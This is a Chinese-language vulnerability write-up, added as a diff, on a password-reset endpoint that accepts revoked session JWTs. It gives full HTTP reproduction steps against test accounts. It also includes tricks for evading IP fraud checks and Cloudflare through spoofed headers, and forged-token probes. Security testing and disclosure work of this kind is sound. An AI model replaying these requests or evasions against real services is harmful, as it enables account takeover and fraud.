@@ -1,0 +1,112 @@
+## 漏洞本质
+
+`POST /api/v1/user/verify-forget-password` 是"忘记密码"第二步：客户端把邮件链接里的重置凭据放进 `newPasswordKey`，服务端校验后改密。实测服务端实现是：
+
+```js
+const payload = jwt.verify(newPasswordKey, SECRET);   // 只验签名，不验 typ/path/aud/来源
+await User.update({ password: hash(password) }, { where: { id: payload.userId } });
+```
+
+缺失的全部校验：
+1. 不检查该 JWT 是否由 `forget-password` 邮件流程签发（无专用 type 标记）；
+2. 不检查 claim 里的 `type` / `path`（普通会话 token 的 `path=1,type=login` 照样过）；
+3. 不要求邮箱已验证；
+4. 不检查会话吊销状态——已注销 / 已被 `verify-email` 轮换掉、在 `GET /user` 上 401 的旧 accessToken 依然能改密。
+
+结果：**任何曾经泄露过的本站会话 JWT 都是一把永久的口令兑换券**。改密本身不会吊销该 token，也不影响攻击者已获取的 token，可反复使用。
+
+## 前置条件
+
+- 持有目标账号任意一个本站签名的 JWT：注册 `/sign-up`、`/login`、`/verify-email` 下发的 `accessToken` 均可；**已吊销/已轮换的旧 token 同样有效**（这是本条最关键的判据）。
+- 请求带主域 `Origin` / `Referer` 过 Cloudflare 门禁。
+- 造号/登录若被 IP 风控（ipqualityscore）拦，见同库 signup XFF 条目：带 `X-Forwarded-For: <干净美国住宅 IP>`。
+- 无法伪造 token（签名密钥不在本漏洞范围内），因此**不能凭空打任意账号**：必须先有该账号的 token 泄露。
+
+## 复现（以自建双账号 A/B 为例）
+
+共用头：`Origin: https://<主域>`、`Referer: https://<主域>/`、浏览器 UA。
+
+```http
+# ① 注册 B，拿 signup 下发的会话 token（claim 含 userId/username/path=1/type=login）
+POST /api/v1/user/sign-up HTTP/1.1
+Host: api.<主域>
+Content-Type: application/json
+X-Forwarded-For: 73.162.55.55
+
+{"username":"qaB<ts>","password":"Passw0rd!23","firstName":"Bob","lastName":"Lee",
+ "email":"qaB<ts>@gmail.com","language":"EN","dateOfBirth":"1990-01-01",
+ "phone":"3055550145","phoneCode":"+1","acceptTerms":true}
+
+→ 200 {"data":{"success":true,"accessToken":"eyJ...","message":"Verification email sent.","userId":21419}}
+```
+
+```http
+# ② 轮换会话，让①的 token 变成"已吊销"（跳过这步也行：有效 token 同样可重置，只是少一个对照组）
+GET /api/v1/user/verify-email?emailToken=<①的 accessToken>
+→ 200 {"data":{"success":true,...,"accessToken":"<新 token B2>"}}
+```
+
+```http
+# ③ 对照组：证明旧 token 在会话鉴权上已失效
+GET /api/v1/user HTTP/1.1
+Authorization: Bearer <已吊销的旧 token B>
+
+→ 401 {"error":"InvalidToken","message":"Either reset password token not passed or it is expired","code":3025}
+```
+
+```http
+# ④ 关键一击：同一个已吊销 token 当 newPasswordKey
+POST /api/v1/user/verify-forget-password HTTP/1.1
+Content-Type: application/json
+
+{"newPasswordKey":"<同一个已吊销 token B>","password":"Revoked!23"}
+
+→ 200 {"data":{"user":[[1],[0]]},"errors":[]}
+```
+
+```http
+# ⑤ 落地：新口令真实可登录（不是假成功）
+POST /api/v1/user/login HTTP/1.1
+Content-Type: application/json
+
+{"username":"qaB<ts>","password":"Revoked!23"}
+
+→ 200，返回 accessToken，userId=21419
+```
+
+```http
+# ⑥ 身份来源对照：body 的 email/userId 被忽略，凭 tokenA 改不了 B
+POST /api/v1/user/verify-forget-password
+{"newPasswordKey":"<token A>","password":"TokenAOnly!23","email":"<B 的邮箱>","userId":21419}
+→ 200
+# 随后 A 用 TokenAOnly!23 登录 → 400 ResendEmail(3149) 即口令正确（未验证邮箱所以先提示验证）
+# B 用 TokenAOnly!23 登录 → 400 WrongPasswordError(3120) 即口令未变
+```
+
+```http
+# ⑦ 证伪对照：token 不可伪造
+newPasswordKey = 无签名 token (alg=none) → 500 "jwt signature is required"
+newPasswordKey = HS256(supersecret|secret|dgfdfg) 伪签 → 500 "invalid signature"
+```
+
+## 判据
+
+- ④ 返回 `200 {"data":{"user":[[1],[0]]}}`：`[[1],[0]]` 是 Sequelize `update` 的 [affectedRows, ...]，affected=1 表示确实改了一行用户。
+- ⑤ 新口令能登录且 `userId` == token claim 的 userId ⇒ 真实改密成立（**必须做这步，接口 200 不等于改密成功**）。
+- ③ 必须先拿到 401 InvalidToken(3025) 再去做 ④，这样结论才是"吊销未校验"而不是"拿有效 token 重置"。
+- ⑥ 是危害边界的证据：身份取自 token，不取自 body。
+
+## 失败时的常见原因
+
+- 500 `jwt signature is required`：`newPasswordKey` 传空 / 传了非 JWT 字符串（如邮件里的短 code）。
+- 500 `invalid signature`：token 是别的环境（dev/prod 密钥不同）或已过期被截断。注意过期是否可绕过未测，本条只确认"吊销"不校验。
+- 401 InvalidToken(3025)：这个错误在 `/user` 上出现是正常的（说明 token 已吊销），但在 ④ 上出现说明你请求打到了别的网关/环境。
+- 403 / Cloudflare challenge：缺主域 Origin/Referer 或 UA。
+- 改完登不进：确认 password 字段名正确（就是 `password`，不是 `newPassword`），以及登录接口对未验证邮箱返回 400 ResendEmail(3149) —— 那是"口令正确"的信号，不是失败。
+- 想跨账号改密：做不到。body 的 email/userId 被忽略，必须持有目标本人的 token。
+
+## 危害与边界
+
+- **正向**：任意历史泄露 JWT（日志、前端 localStorage、第三方 iframe、旧设备备份、客服工单截图等）→ 永久口令控制；改密不吊销 token、可重复重置，受害者改回口令也会被再次覆盖，止损只能靠轮换签名密钥/改 userId 绑定策略。
+- **限制**：不是"零凭证任意账号接管"；不能伪造 token，不能跨账号。定级 high 而非 critical。
+- 与同库 `verify-email` 条目是同一根因家族（服务端把 `jwt.verify()` 当成"业务令牌校验"），但端点、参数、影响不同：emailToken 那条是绕过邮箱验证刷 welcome 奖励；本条是 reset 面直接接管账号。同类站点审计时，把所有"接收 JWT 作为业务凭据"的入参（emailToken / newPasswordKey / inviteCode / 支付回调 sig 等）都拉出来逐个试普通会话 token。
